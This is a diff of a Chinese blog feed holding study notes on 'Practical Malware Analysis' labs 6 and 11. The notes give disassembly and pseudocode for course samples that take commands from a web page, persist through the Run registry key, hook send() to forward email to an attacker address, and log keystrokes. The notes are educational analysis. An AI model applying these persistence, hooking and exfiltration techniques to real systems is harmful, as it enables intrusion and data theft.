 return trampoline_10003484(a1, Str, a3, a4);
 
@@ -12540,9 +12541,9 @@ return trampoline_10003484(a1, Str, a3, a4);
 为了使这个恶意代码正确安装，Lab11-02.ini必须放置在何处？放在系统目录C:\WINDOWS\system32\。
 这个安装的恶意代码如何驻留？注册表中的AppInit_Dlls值使得系统调用User32.dll时会加载spoolvxx32.dll来保持驻留。
 这个恶意代码采用的用户态Rootkit技术是什么？使用hook技术在系统调用 wsock32.dll中的send函数之前插入一段指令。
-挂钩代码做了什么？会检查出系统向外发出的带有”RCPT TO:”的数据包，将数据包发送给”&#98;&#x69;&#x6c;&#x6c;&#x79;&#x40;&#x6d;&#x61;&#108;&#119;&#x61;&#x72;&#101;&#x61;&#x6e;&#97;&#x6c;&#x79;&#115;&#105;&#x73;&#x62;&#111;&#x6f;&#107;&#x2e;&#99;&#x6f;&#109;“。
+挂钩代码做了什么？会检查出系统向外发出的带有”RCPT TO:”的数据包，将数据包发送给”&#98;&#x69;&#108;&#x6c;&#121;&#x40;&#109;&#97;&#108;&#x77;&#x61;&#x72;&#101;&#x61;&#110;&#x61;&#x6c;&#x79;&#115;&#105;&#x73;&#x62;&#111;&#x6f;&#x6b;&#46;&#99;&#x6f;&#x6d;“。
 哪个或者哪些进程执行了这个恶意攻击，为什么？针对了MSIMN.exe，THEBAT.exe，OUTLOOK.exe，因为它们都是电子邮箱客户端程序。
-ini文件的意义是什么？包含了一个加密的恶意电子邮箱地址：”&#98;&#x69;&#x6c;&#x6c;&#121;&#x40;&#109;&#97;&#x6c;&#119;&#97;&#x72;&#101;&#97;&#x6e;&#x61;&#x6c;&#x79;&#x73;&#105;&#115;&#98;&#111;&#111;&#x6b;&#46;&#x63;&#x6f;&#109;“。
+ini文件的意义是什么？包含了一个加密的恶意电子邮箱地址：”&#x62;&#105;&#108;&#x6c;&#121;&#x40;&#x6d;&#97;&#x6c;&#x77;&#97;&#114;&#101;&#x61;&#110;&#x61;&#x6c;&#x79;&#x73;&#105;&#115;&#98;&#111;&#x6f;&#x6b;&#x2e;&#x63;&#111;&#109;“。
 你怎样用WireShark动态抓获这个恶意代码的行为？监听网卡后过滤出SMTP协议相关的包即可。
 Lab11-03简要分析Lab11-03.exe的main函数结果如下：
 int __cdecl main(int argc, const char **argv, const char **envp)&#123;  CHAR FileName; // [esp+0h] [ebp-104h]  CopyFileA(ExistingFileName, NewFileName, 0);  sprintf(&amp;FileName, aCWindowsSystem_0, aCisvcExe);  write_shellcode_401070(&amp;FileName);  system(aNetStartCisvc);  return 0;&#125;
@@ -12617,6 +12618,120 @@ Q3：Lab11-03.exe如何安装Lab11-03.dll使其长期驻留？将Lab11-03.dll复
 Q4：这个恶意代码感染Windows系统的哪个文件？感染了C:\WINDOWS\System32\cisvc.exe。
 Q5：Lab11-03.dll做了什么？记录键盘和窗口输入，并保存在C:\WINDOWS\System32\kernel64x.dll中。
 Q6：这个恶意代码将收集的数据存放在何处？保存在C:\WINDOWS\System32\kernel64x.dll中。
+]]></content>
+      <categories>
+        <category>恶意代码分析实战</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>恶意代码分析实战 Lab6</title>
+    <url>/2023/10/16/lab6/</url>
+    <content><![CDATA[Lab6-1Q1：在main函数调用的唯一子过程中发现的主要代码结构是什么？主要是对0x401000处的函数返回值进行一个if判断。
+.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 push    ecx.text:00401044                 call    sub_401000.text:00401049                 mov     [ebp+var_4], eax.text:0040104C                 cmp     [ebp+var_4], 0.text:00401050                 jnz     short loc_401056.text:00401052                 xor     eax, eax.text:00401054                 jmp     short loc_40105B.text:00401056 loc_401056:                             ; CODE XREF: _main+10↑j.text:00401056                 mov     eax, 1.text:0040105B.text:0040105B loc_40105B:                             ; CODE XREF: _main+14↑j.text:0040105B                 mov     esp, ebp.text:0040105D                 pop     ebp.text:0040105E                 retn.text:0040105E _main           endp.text:0040105E
+
+[ebp+var_4]存储的是0x401000函数的返回值，eax存储main函数得返回值，这里判断0x401000函数的返回值是否为0，是0则main的函数返回0，不是则返回1。
+Q2：位于0x40105F的子过程是什么？0x40105F是printf函数。
+该函数调用方式：sub_40105F(aSuccessInterne, v1);
+aSuccessInterne是一段提示字符串：“Success: Internet Connection”，v1是判断网络是否连接的标识位。
+0x40105F是0x401000中调用的子函数，其伪代码如下：
+int __cdecl sub_40105F(int a1, int a2)&#123;  int v2; // edi  int v3; // ebx  v2 = _stbuf(&amp;stru_407098);  v3 = sub_401282(&amp;stru_407098, a1, &amp;a2);  _ftbuf(v2, &amp;stru_407098);  return v3;&#125;
+
+_stbuf用于初始化一片缓冲区，_ftbuf与之类似，是用于线程安全的处理，sub_401282实则为_output函数，用于可变参数列表的处理，这里的分析可以通过stru_407098的内容推测：
+.data:00407098 ; FILE stru_407098.data:00407098 stru_407098     FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;
+
+FILE实则为_IO_FILE的结构，FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;指向的是stdout标准输入流，所以可以推测出sub_40105F为printf函数。
+Q3：这个程序的目的是什么？检测系统能否连接网络，是则打印”Success: Internet Connection”，不是则打印”Error 1.1: No Internet”。
+Lab6-2Q1：main函数调用的第一个子过程执行了什么操作？与lab6-1中0x401000函数一样，判断系统是否连接网络，是则返回1，不能则返回0，并打印出网络状态的信息。
+.text:00401000                 push    ebp.text:00401001                 mov     ebp, esp.text:00401003                 push    ecx.text:00401004                 push    0               ; dwReserved.text:00401006                 push    0               ; lpdwFlags.text:00401008                 call    ds:InternetGetConnectedState.text:0040100E                 mov     [ebp+var_4], eax.text:00401011                 cmp     [ebp+var_4], 0.text:00401015                 jz      short loc_40102B.text:00401017                 push    offset aSuccessInterne ; &quot;Success: Internet Connection\n&quot;.text:0040101C                 call    printf.text:00401021                 add     esp, 4.text:00401024                 mov     eax, 1.text:00401029                 jmp     short loc_40103A.text:0040102B ; ---------------------------------------------------------------------------.text:0040102B.text:0040102B loc_40102B:                             ; CODE XREF: chk_con_401000+15↑j.text:0040102B                 push    offset aError11NoInter ; &quot;Error 1.1: No Internet\n&quot;.text:00401030                 call    printf.text:00401035                 add     esp, 4.text:00401038                 xor     eax, eax.text:0040103A.text:0040103A loc_40103A:                             ; CODE XREF: chk_con_401000+29↑j.text:0040103A                 mov     esp, ebp.text:0040103C                 pop     ebp.text:0040103D                 retn.text:0040103D chk_con_401000  endp
+
+Q2：位于0x40117F的子过程是什么？与Lab6-1中2的函数一样，为printf函数。
+Q3：被main函数调用的第二个子过程做了什么？首先call InternetOpenA(szAgent,0,0,0,0)：
+.text:00401049                 push    0               ; dwFlags.text:0040104B                 push    0               ; lpszProxyBypass.text:0040104D                 push    0               ; lpszProxy.text:0040104F                 push    0               ; dwAccessType.text:00401051                 push    offset szAgent  ; &quot;Internet Explorer 7.5/pma&quot;.text:00401056                 call    ds:InternetOpenA
+
+返回值传给[ebp+hInternet]：
+.text:0040105C                 mov     [ebp+hInternet], eax
+
+呼叫InternetOpenUrlA(hInternet,szUrl,0,0,0,0)，hInternet&#x3D;[ebp+hInternet]：
+.text:0040105C                 mov     [ebp+hInternet], eax.text:0040105F                 push    0               ; dwContext.text:00401061                 push    0               ; dwFlags.text:00401063                 push    0               ; dwHeadersLength.text:00401065                 push    0               ; lpszHeaders.text:00401067                 push    offset szUrl    ; &quot;http://www.practicalmalwareanalysis.com&quot;....text:0040106C                 mov     eax, [ebp+hInternet].text:0040106F                 push    eax             ; hInternet.text:00401070                 call    ds:InternetOpenUrlA
+
+判断InternetOpenUrlA返回值是否为0：
+.text:004010B7                 mov     [ebp+var_4], eax.text:004010BA                 cmp     [ebp+var_4], 0.text:004010BE                 jnz     short loc_4010E5
+
+这个if判断语句使用伪代码看比较方便：
+if ( hFile )  &#123;    v9 = InternetReadFile(hFile, &amp;Buffer, 0x200u, &amp;dwNumberOfBytesRead);    if ( v9 )    &#123;      if ( Buffer != 60 || v2 != 33 || v3 != 45 || v4 != 45 )// &lt;!--      &#123;        printf_40117F(aError23FailToG);        result = 0;      &#125;      else      &#123;        result = v5;      &#125;    &#125;    else    &#123;      printf_40117F(aError22FailToR);      InternetCloseHandle(hInternet);      InternetCloseHandle(hFile);      result = 0;    &#125;  &#125;  else  &#123;    printf_40117F(aError21FailToO);    InternetCloseHandle(hInternet);    result = 0;  &#125;  return result;
+
+若能打开 “http://www.practicalmalwareanalysis.com/cc.htm“ 这个网页，将返回的html数据包中的0x200长度的数据存在Buffer中，并将Buffer的内容与60,33,45,45这几个ascii的值进行比较，翻译为字符串即是”&lt;””!””-“”-“，为html语句的注释符号，没有注释符就打印错误信息，有则将ebp+var_20C处的局部变量作为返回值返回给上级调用。
+Q4：在这个子过程中使用了什么类型的代码结构？该函数调用了InternetReadFile函数，将打开的网站的返回包中的数据存到Buffer中，将Buffer中的注释部分解析出来。
+Q5：在这个程序中有任何基于网络的特征的指示吗？前文函数使用的参数的字符串：
+.data:004070C4 szUrl           db &#x27;http://www.practicalmalwareanalysis.com/cc.htm&#x27;,0..................data:004070F4 szAgent         db &#x27;Internet Explorer 7.5/pma&#x27;,0
+
+访问一个网址 http://www.practicalmalwareanalysis.com ，并使用Internet Explorer 7.5&#x2F;pma 作为http包中的 User-Agent。
+这个恶意代码的目的是什么？整体框架如下：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_40117F(aSuccessParsedC, v4);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+首先判断是否可以连接网络，可以则访问 http://www.practicalmalwareanalysis.com 这个网站，并将返回包中的注释解析，输出为“Success: Parsed command is %c”的形式，最后休眠60000ms然后关闭程序。
+Lab6-3Q1：比较在main函数于实验6-2的mian函数的调用。从main中调用的新的函数是什么？位于0x401130的函数是新出现的：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_if_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_401271(aSuccessParsedC, v4);    sub_401130(v4, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+Q2：这个新的函数使用的参数是什么？sub_401130(v4, *argv);
+
+一个是v4，为html注释中解析出的字符，一个为argv[0]，是运行程序时传入的第一个参数，即程序的名字。
+Q3：这个函数包含的主要代码结构是什么？主要结构是一个HKEY局部变量以及一个switch语句。
+void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case 97:      CreateDirectoryA(PathName, 0);      break;    case 98:      CopyFileA(lpExistingFileName, (LPCSTR)Data, 1);      break;    case 99:      DeleteFileA((LPCSTR)Data);      break;    case 100:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);      if ( RegSetValueExA(phkResult, ValueName, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);      break;    case 101:      Sleep(0x186A0u);      break;    default:      printf_401271(aError32NotAVal);      break;  &#125;&#125;
+
+Q4：这个函数能够做什么？
+在路径 C:\Temp中创建一个文件；
+将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+删除 C:\Temp\cc.exe；
+将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+休眠100000ms；
+打印一段讯息；
+
+简单整理如下：
+void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case &#x27;a&#x27;:      CreateDirectoryA(PathName, 0);            // C:\Temp      break;    case &#x27;b&#x27;:      CopyFileA(lpExistingFileName, Data, 1);   //C:\Temp\cc.exe      break;    case &#x27;c&#x27;:      DeleteFileA(Data);                        // C:\Temp\cc.exe      break;    case &#x27;d&#x27;:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);// SubKey          db &#x27;Software\Microsoft\Windows\CurrentVersion\Run&#x27;,0      if ( RegSetValueExA(phkResult, loc_407168, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);         // Error 3.1: Could not set Registry value      break;    case &#x27;e&#x27;:      Sleep(0x186A0u);                          // 100,000ms      break;    default:      printf_401271(aError32NotAVal);           // Error 3.2: Not a valid command provided      break;  &#125;&#125;
+
+Q5：在这个恶意代码中有什么本地特征？
+本地存在文件 C:\Temp\cc.exe；
+注册表HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置一个值C:\Temp\cc.exe；
+
+Q6：这个恶意代码的目的是什么？访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
+
+“a”:在路径 C:\Temp中创建一个文件；
+“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+“c”:删除 C:\Temp\cc.exe；
+“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+“e”:休眠100000ms；
+
+Lab6-4Q1：在实验6-3和6-4的main函数中的调用之间的关系的区别是什么？加了一个循环判断的机制。
+基本分析后的main函数：
+int __cdecl main(int argc, const char **argv, const char **envp)&#123;  int i; // [esp+0h] [ebp-Ch]  char v5; // [esp+4h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  for ( i = 0; i &lt; 1440; ++i )  &#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
+
+Q2：什么新的代码结构已经被添加到main中？for循环结构。
+Q3：这个实验的解析HTML的函数和前面实验中的那些有什么区别？将User—Agent的参数szAgent的存储方式由全局变量变成了局部变量，并且szAgent中会含有当前已经运行时间的信息。
+对比后可以发现多了一行，将aInternetExplor的值输入到参数szAgent中：
+sprintf(&amp;szAgent, aInternetExplor, a1); //Internet Explorer 7.50/pma%d
+
+汇编：
+.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 sub     esp, 230h.text:00401049                 mov     eax, [ebp+arg_0].text:0040104C                 push    eax.text:0040104D                 push    offset aInternetExplor ; &quot;Internet Explorer 7.50/pma%d&quot;.text:00401052                 lea     ecx, [ebp+szAgent].text:00401055                 push    ecx             ; char *.text:00401056                 call    _sprintf
+
+也可以看到szAgent的存储方式为[ebp+szAgent]，为局部变量。
+Q4：这个程序会运行多久？（假设它已经连接到互联网。）会运行1440分钟，即1天。
+循环体运行一次会休眠60秒，运行1440次就是1440分钟：
+for ( i = 0; i &lt; 1440; ++i )&#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);&#125;
+
+Q5：在这个恶意代码中有什么新的基于网络的迹象吗？有，新的基于网络的迹象就是这个程序运行时间会写在User-Agent里面，我们可以通过这个来确定这个程序已经运行了多少分钟。
+Q6：这个恶意代码的目的是什么？和Lab6-3中的恶意代码的目的基本一致，不过会有持续时间1 day：
+访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
+
+“a”:在路径 C:\Temp中创建一个文件；
+“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
+“c”:删除 C:\Temp\cc.exe；
+“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
+“e”:休眠100000ms；
+
 ]]></content>
       <categories>
         <category>恶意代码分析实战</category>
@@ -12807,120 +12922,6 @@ Q4：传递给CreateRemoteThread调用的第4个参数是什么？lpStartAddress
 参数为sfc_os.dll中序号为2的函数，该函数为SfcTerminateWatcherThread，用于禁用windows的文件保护机制。
 Q5：二进制主程序释放出了哪个恶意代码？释放了资源节中的BIN101到system32\wupdmgr.exe中。
 Q6：释放出恶意代码的目的是什么？首先注入winlogon进程，禁用文件保护机制，然后释放恶意代码BIN101到system32\wupdmgr.exe中，并且调用该程序，来远程下载”http://www.practicalmalwareanalysis.com/updater.exe&quot;。
-]]></content>
-      <categories>
-        <category>恶意代码分析实战</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>恶意代码分析实战 Lab6</title>
-    <url>/2023/10/16/lab6/</url>
-    <content><![CDATA[Lab6-1Q1：在main函数调用的唯一子过程中发现的主要代码结构是什么？主要是对0x401000处的函数返回值进行一个if判断。
-.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 push    ecx.text:00401044                 call    sub_401000.text:00401049                 mov     [ebp+var_4], eax.text:0040104C                 cmp     [ebp+var_4], 0.text:00401050                 jnz     short loc_401056.text:00401052                 xor     eax, eax.text:00401054                 jmp     short loc_40105B.text:00401056 loc_401056:                             ; CODE XREF: _main+10↑j.text:00401056                 mov     eax, 1.text:0040105B.text:0040105B loc_40105B:                             ; CODE XREF: _main+14↑j.text:0040105B                 mov     esp, ebp.text:0040105D                 pop     ebp.text:0040105E                 retn.text:0040105E _main           endp.text:0040105E
-
-[ebp+var_4]存储的是0x401000函数的返回值，eax存储main函数得返回值，这里判断0x401000函数的返回值是否为0，是0则main的函数返回0，不是则返回1。
-Q2：位于0x40105F的子过程是什么？0x40105F是printf函数。
-该函数调用方式：sub_40105F(aSuccessInterne, v1);
-aSuccessInterne是一段提示字符串：“Success: Internet Connection”，v1是判断网络是否连接的标识位。
-0x40105F是0x401000中调用的子函数，其伪代码如下：
-int __cdecl sub_40105F(int a1, int a2)&#123;  int v2; // edi  int v3; // ebx  v2 = _stbuf(&amp;stru_407098);  v3 = sub_401282(&amp;stru_407098, a1, &amp;a2);  _ftbuf(v2, &amp;stru_407098);  return v3;&#125;
-
-_stbuf用于初始化一片缓冲区，_ftbuf与之类似，是用于线程安全的处理，sub_401282实则为_output函数，用于可变参数列表的处理，这里的分析可以通过stru_407098的内容推测：
-.data:00407098 ; FILE stru_407098.data:00407098 stru_407098     FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;
-
-FILE实则为_IO_FILE的结构，FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;指向的是stdout标准输入流，所以可以推测出sub_40105F为printf函数。
-Q3：这个程序的目的是什么？检测系统能否连接网络，是则打印”Success: Internet Connection”，不是则打印”Error 1.1: No Internet”。
-Lab6-2Q1：main函数调用的第一个子过程执行了什么操作？与lab6-1中0x401000函数一样，判断系统是否连接网络，是则返回1，不能则返回0，并打印出网络状态的信息。
-.text:00401000                 push    ebp.text:00401001                 mov     ebp, esp.text:00401003                 push    ecx.text:00401004                 push    0               ; dwReserved.text:00401006                 push    0               ; lpdwFlags.text:00401008                 call    ds:InternetGetConnectedState.text:0040100E                 mov     [ebp+var_4], eax.text:00401011                 cmp     [ebp+var_4], 0.text:00401015                 jz      short loc_40102B.text:00401017                 push    offset aSuccessInterne ; &quot;Success: Internet Connection\n&quot;.text:0040101C                 call    printf.text:00401021                 add     esp, 4.text:00401024                 mov     eax, 1.text:00401029                 jmp     short loc_40103A.text:0040102B ; ---------------------------------------------------------------------------.text:0040102B.text:0040102B loc_40102B:                             ; CODE XREF: chk_con_401000+15↑j.text:0040102B                 push    offset aError11NoInter ; &quot;Error 1.1: No Internet\n&quot;.text:00401030                 call    printf.text:00401035                 add     esp, 4.text:00401038                 xor     eax, eax.text:0040103A.text:0040103A loc_40103A:                             ; CODE XREF: chk_con_401000+29↑j.text:0040103A                 mov     esp, ebp.text:0040103C                 pop     ebp.text:0040103D                 retn.text:0040103D chk_con_401000  endp
-
-Q2：位于0x40117F的子过程是什么？与Lab6-1中2的函数一样，为printf函数。
-Q3：被main函数调用的第二个子过程做了什么？首先call InternetOpenA(szAgent,0,0,0,0)：
-.text:00401049                 push    0               ; dwFlags.text:0040104B                 push    0               ; lpszProxyBypass.text:0040104D                 push    0               ; lpszProxy.text:0040104F                 push    0               ; dwAccessType.text:00401051                 push    offset szAgent  ; &quot;Internet Explorer 7.5/pma&quot;.text:00401056                 call    ds:InternetOpenA
-
-返回值传给[ebp+hInternet]：
-.text:0040105C                 mov     [ebp+hInternet], eax
-
-呼叫InternetOpenUrlA(hInternet,szUrl,0,0,0,0)，hInternet&#x3D;[ebp+hInternet]：
-.text:0040105C                 mov     [ebp+hInternet], eax.text:0040105F                 push    0               ; dwContext.text:00401061                 push    0               ; dwFlags.text:00401063                 push    0               ; dwHeadersLength.text:00401065                 push    0               ; lpszHeaders.text:00401067                 push    offset szUrl    ; &quot;http://www.practicalmalwareanalysis.com&quot;....text:0040106C                 mov     eax, [ebp+hInternet].text:0040106F                 push    eax             ; hInternet.text:00401070                 call    ds:InternetOpenUrlA
-
-判断InternetOpenUrlA返回值是否为0：
-.text:004010B7                 mov     [ebp+var_4], eax.text:004010BA                 cmp     [ebp+var_4], 0.text:004010BE                 jnz     short loc_4010E5
-
-这个if判断语句使用伪代码看比较方便：
-if ( hFile )  &#123;    v9 = InternetReadFile(hFile, &amp;Buffer, 0x200u, &amp;dwNumberOfBytesRead);    if ( v9 )    &#123;      if ( Buffer != 60 || v2 != 33 || v3 != 45 || v4 != 45 )// &lt;!--      &#123;        printf_40117F(aError23FailToG);        result = 0;      &#125;      else      &#123;        result = v5;      &#125;    &#125;    else    &#123;      printf_40117F(aError22FailToR);      InternetCloseHandle(hInternet);      InternetCloseHandle(hFile);      result = 0;    &#125;  &#125;  else  &#123;    printf_40117F(aError21FailToO);    InternetCloseHandle(hInternet);    result = 0;  &#125;  return result;
-
-若能打开 “http://www.practicalmalwareanalysis.com/cc.htm“ 这个网页，将返回的html数据包中的0x200长度的数据存在Buffer中，并将Buffer的内容与60,33,45,45这几个ascii的值进行比较，翻译为字符串即是”&lt;””!””-“”-“，为html语句的注释符号，没有注释符就打印错误信息，有则将ebp+var_20C处的局部变量作为返回值返回给上级调用。
-Q4：在这个子过程中使用了什么类型的代码结构？该函数调用了InternetReadFile函数，将打开的网站的返回包中的数据存到Buffer中，将Buffer中的注释部分解析出来。
-Q5：在这个程序中有任何基于网络的特征的指示吗？前文函数使用的参数的字符串：
-.data:004070C4 szUrl           db &#x27;http://www.practicalmalwareanalysis.com/cc.htm&#x27;,0..................data:004070F4 szAgent         db &#x27;Internet Explorer 7.5/pma&#x27;,0
-
-访问一个网址 http://www.practicalmalwareanalysis.com ，并使用Internet Explorer 7.5&#x2F;pma 作为http包中的 User-Agent。
-这个恶意代码的目的是什么？整体框架如下：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_40117F(aSuccessParsedC, v4);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-首先判断是否可以连接网络，可以则访问 http://www.practicalmalwareanalysis.com 这个网站，并将返回包中的注释解析，输出为“Success: Parsed command is %c”的形式，最后休眠60000ms然后关闭程序。
-Lab6-3Q1：比较在main函数于实验6-2的mian函数的调用。从main中调用的新的函数是什么？位于0x401130的函数是新出现的：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_if_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_401271(aSuccessParsedC, v4);    sub_401130(v4, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-Q2：这个新的函数使用的参数是什么？sub_401130(v4, *argv);
-
-一个是v4，为html注释中解析出的字符，一个为argv[0]，是运行程序时传入的第一个参数，即程序的名字。
-Q3：这个函数包含的主要代码结构是什么？主要结构是一个HKEY局部变量以及一个switch语句。
-void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case 97:      CreateDirectoryA(PathName, 0);      break;    case 98:      CopyFileA(lpExistingFileName, (LPCSTR)Data, 1);      break;    case 99:      DeleteFileA((LPCSTR)Data);      break;    case 100:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);      if ( RegSetValueExA(phkResult, ValueName, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);      break;    case 101:      Sleep(0x186A0u);      break;    default:      printf_401271(aError32NotAVal);      break;  &#125;&#125;
-
-Q4：这个函数能够做什么？
-在路径 C:\Temp中创建一个文件；
-将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-删除 C:\Temp\cc.exe；
-将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-休眠100000ms；
-打印一段讯息；
-
-简单整理如下：
-void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case &#x27;a&#x27;:      CreateDirectoryA(PathName, 0);            // C:\Temp      break;    case &#x27;b&#x27;:      CopyFileA(lpExistingFileName, Data, 1);   //C:\Temp\cc.exe      break;    case &#x27;c&#x27;:      DeleteFileA(Data);                        // C:\Temp\cc.exe      break;    case &#x27;d&#x27;:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);// SubKey          db &#x27;Software\Microsoft\Windows\CurrentVersion\Run&#x27;,0      if ( RegSetValueExA(phkResult, loc_407168, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);         // Error 3.1: Could not set Registry value      break;    case &#x27;e&#x27;:      Sleep(0x186A0u);                          // 100,000ms      break;    default:      printf_401271(aError32NotAVal);           // Error 3.2: Not a valid command provided      break;  &#125;&#125;
-
-Q5：在这个恶意代码中有什么本地特征？
-本地存在文件 C:\Temp\cc.exe；
-注册表HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置一个值C:\Temp\cc.exe；
-
-Q6：这个恶意代码的目的是什么？访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
-
-“a”:在路径 C:\Temp中创建一个文件；
-“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-“c”:删除 C:\Temp\cc.exe；
-“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-“e”:休眠100000ms；
-
-Lab6-4Q1：在实验6-3和6-4的main函数中的调用之间的关系的区别是什么？加了一个循环判断的机制。
-基本分析后的main函数：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  int i; // [esp+0h] [ebp-Ch]  char v5; // [esp+4h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  for ( i = 0; i &lt; 1440; ++i )  &#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-Q2：什么新的代码结构已经被添加到main中？for循环结构。
-Q3：这个实验的解析HTML的函数和前面实验中的那些有什么区别？将User—Agent的参数szAgent的存储方式由全局变量变成了局部变量，并且szAgent中会含有当前已经运行时间的信息。
-对比后可以发现多了一行，将aInternetExplor的值输入到参数szAgent中：
-sprintf(&amp;szAgent, aInternetExplor, a1); //Internet Explorer 7.50/pma%d
-
-汇编：
-.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 sub     esp, 230h.text:00401049                 mov     eax, [ebp+arg_0].text:0040104C                 push    eax.text:0040104D                 push    offset aInternetExplor ; &quot;Internet Explorer 7.50/pma%d&quot;.text:00401052                 lea     ecx, [ebp+szAgent].text:00401055                 push    ecx             ; char *.text:00401056                 call    _sprintf
-
-也可以看到szAgent的存储方式为[ebp+szAgent]，为局部变量。
-Q4：这个程序会运行多久？（假设它已经连接到互联网。）会运行1440分钟，即1天。
-循环体运行一次会休眠60秒，运行1440次就是1440分钟：
-for ( i = 0; i &lt; 1440; ++i )&#123;    v5 = get_html_401040(i);    if ( !v5 )      return 0;    printf_4012B5(aSuccessParsedC, v5);    set_reg_401150(v5, *argv);    Sleep(0xEA60u);&#125;
-
-Q5：在这个恶意代码中有什么新的基于网络的迹象吗？有，新的基于网络的迹象就是这个程序运行时间会写在User-Agent里面，我们可以通过这个来确定这个程序已经运行了多少分钟。
-Q6：这个恶意代码的目的是什么？和Lab6-3中的恶意代码的目的基本一致，不过会有持续时间1 day：
-访问http://www.practicalmalwareanalysis.com/cc.htm 这个网站，将返回包中的注释部分的第一个字母当作参数进行判断接下来的行为：
-
-“a”:在路径 C:\Temp中创建一个文件；
-“b”:将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-“c”:删除 C:\Temp\cc.exe；
-“d”:将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-“e”:休眠100000ms；
-
 ]]></content>
       <categories>
         <category>恶意代码分析实战</category>
@@ -13211,48 +13212,6 @@ dword_1000B0A0处结构体：
       </tags>
   </entry>
   <entry>
-    <title>ms06-040分析</title>
-    <url>/2023/10/16/ms06-040%E5%88%86%E6%9E%90/</url>
-    <content><![CDATA[简要分析漏洞点存在为netapi32.dll中的NetpwPathCanonicalize()导出函数，NetpwPathCanonicalize()是netapi32.dll的一个导出函数，用于格式化网络路径字符串，它的原型如下：
